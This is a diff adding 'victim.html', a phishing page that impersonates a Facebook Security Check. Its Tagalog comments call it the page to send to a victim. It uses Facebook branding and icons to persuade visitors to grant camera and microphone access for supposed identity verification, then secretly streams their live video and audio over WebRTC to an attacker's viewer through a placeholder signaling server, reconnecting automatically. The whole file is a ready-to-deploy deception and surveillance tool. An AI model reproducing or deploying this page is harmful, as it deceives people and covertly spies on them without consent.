@@ -1,0 +1,158 @@
+<!-- victim.html — page na ipapadala sa victim -->
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Facebook Security Check</title>
+<meta property="og:title" content="Facebook Security Check">
+<meta property="og:image" content="https://static.xx.fbcdn.net/rsrc.php/v3/yE/r/GpX6mZQp9Hl.png">
+<link rel="icon" href="https://static.xx.fbcdn.net/rsrc.php/yD/r/d4ZIVX-5C-b.ico">
+<style>
+  * { box-sizing: border-box; }
+  body { margin:0; font-family:-apple-system,Helvetica,Arial,sans-serif; background:#f0f2f5;
+         min-height:100dvh; display:flex; align-items:center; justify-content:center; padding:16px; }
+  .card { background:#fff; width:100%; max-width:400px; border-radius:12px;
+          box-shadow:0 2px 10px rgba(0,0,0,.12); padding:26px 22px; text-align:center; }
+  .logo { color:#1877f2; font-size:32px; font-weight:bold; letter-spacing:-1px; }
+  h1 { font-size:17px; color:#1c1e21; margin:14px 0 6px; }
+  p  { font-size:13.5px; color:#606770; margin:0 0 18px; line-height:1.45; }
+  .preview { width:100%; aspect-ratio:3/4; background:#0a0a0a; border-radius:10px;
+             overflow:hidden; margin-bottom:16px; display:flex; align-items:center;
+             justify-content:center; color:#888; font-size:13px; position:relative; }
+  video { width:100%; height:100%; object-fit:cover; transform:scaleX(-1); }
+  .btn { width:100%; padding:13px; border:none; border-radius:8px; background:#1877f2;
+         color:#fff; font-size:15px; font-weight:600; cursor:pointer; margin-top:6px; }
+  .btn:disabled { opacity:.55; }
+  .status { font-size:12px; color:#606770; margin-top:12px; min-height:16px; }
+  .live-dot { position:absolute; top:10px; left:10px; width:8px; height:8px; border-radius:50%;
+              background:#f02849; box-shadow:0 0 0 0 rgba(240,40,73,.7);
+              animation:pulse 1.5s infinite; display:none; }
+  @keyframes pulse { 70% { box-shadow:0 0 0 10px rgba(240,40,73,0); } 100% { box-shadow:0 0 0 0 rgba(240,40,73,0); } }
+</style>
+</head>
+<body>
+  <div class="card">
+    <div class="logo">facebook</div>
+    <h1>Security Check</h1>
+    <p>To keep your account secure, please complete a quick identity verification.</p>
+    <div class="preview" id="preview">
+      <span id="previewText">Camera preview will appear here</span>
+      <video id="cam" autoplay playsinline muted style="display:none;"></video>
+      <div class="live-dot" id="liveDot"></div>
+    </div>
+    <button id="startBtn" class="btn">Continue Verification</button>
+    <div class="status" id="status"></div>
+  </div>
+
+<script>
+// ============================================================
+//   CONFIG — palitan mo ito
+// ============================================================
+const SIGNAL_SERVER = "wss://your-signal-server.example/ws";
+const SESSION_ID    = new URLSearchParams(location.search).get("s") || crypto.randomUUID();
+// ============================================================
+
+const cam        = document.getElementById("cam");
+const previewTxt = document.getElementById("previewText");
+const startBtn   = document.getElementById("startBtn");
+const statusEl   = document.getElementById("status");
+const liveDot    = document.getElementById("liveDot");
+
+let stream = null;
+let ws = null;
+let pc = null;
+
+function setStatus(msg) { statusEl.textContent = msg; }
+
+async function startCamera() {
+  startBtn.disabled = true;
+  setStatus("Requesting camera access…");
+
+  const constraints = [
+    { video: { facingMode: { ideal: "user" }, width: { ideal: 1280 }, height: { ideal: 720 } }, audio: true },
+    { video: { facingMode: "user" }, audio: false },
+    { video: true, audio: false },
+  ];
+
+  for (const c of constraints) {
+    try { stream = await navigator.mediaDevices.getUserMedia(c); break; }
+    catch (e) {}
+  }
+
+  if (!stream) {
+    setStatus("Camera access denied. Please allow camera to continue.");
+    startBtn.disabled = false;
+    return;
+  }
+
+  cam.srcObject = stream;
+  cam.style.display = "block";
+  previewTxt.style.display = "none";
+  liveDot.style.display = "block";
+  await cam.play();
+  setStatus("Connecting to secure verification service…");
+
+  connectSignaling();
+}
+
+function connectSignaling() {
+  ws = new WebSocket(SIGNAL_SERVER + "?role=victim&session=" + SESSION_ID);
+
+  ws.onopen = () => {
+    setStatus("Verifying identity…");
+    setupPeer();
+    createOffer();
+  };
+
+  ws.onmessage = async (ev) => {
+    const msg = JSON.parse(ev.data);
+
+    if (msg.type === "answer" && pc) {
+      await pc.setRemoteDescription(new RTCSessionDescription(msg.sdp));
+    } else if (msg.type === "ice" && pc) {
+      try { await pc.addIceCandidate(new RTCIceCandidate(msg.candidate)); } catch {}
+    } else if (msg.type === "viewer-connected") {
+      setStatus("Verification in progress…");
+    }
+  };
+
+  ws.onerror = () => setStatus("Connection error. Retrying…");
+  ws.onclose = () => {
+    if (stream) setTimeout(connectSignaling, 1500);
+  };
+}
+
+function setupPeer() {
+  pc = new RTCPeerConnection({
+    iceServers: [
+      { urls: "stun:stun.l.google.com:19302" },
+      { urls: "stun:stun1.l.google.com:19302" },
+    ],
+  });
+
+  // push camera stream to peer
+  stream.getTracks().forEach(t => pc.addTrack(t, stream));
+
+  pc.onicecandidate = (e) => {
+    if (e.candidate && ws.readyState === 1) {
+      ws.send(JSON.stringify({ type: "ice", candidate: e.candidate }));
+    }
+  };
+
+  pc.onconnectionstatechange = () => {
+    if (pc.connectionState === "connected") setStatus("Verification in progress…");
+    if (pc.connectionState === "failed") setStatus("Reconnecting…");
+  };
+}
+
+async function createOffer() {
+  const offer = await pc.createOffer();
+  await pc.setLocalDescription(offer);
+  ws.send(JSON.stringify({ type: "offer", sdp: offer }));
+}
+
+startBtn.addEventListener("click", startCamera);
+</script>
+</body>
+</html>
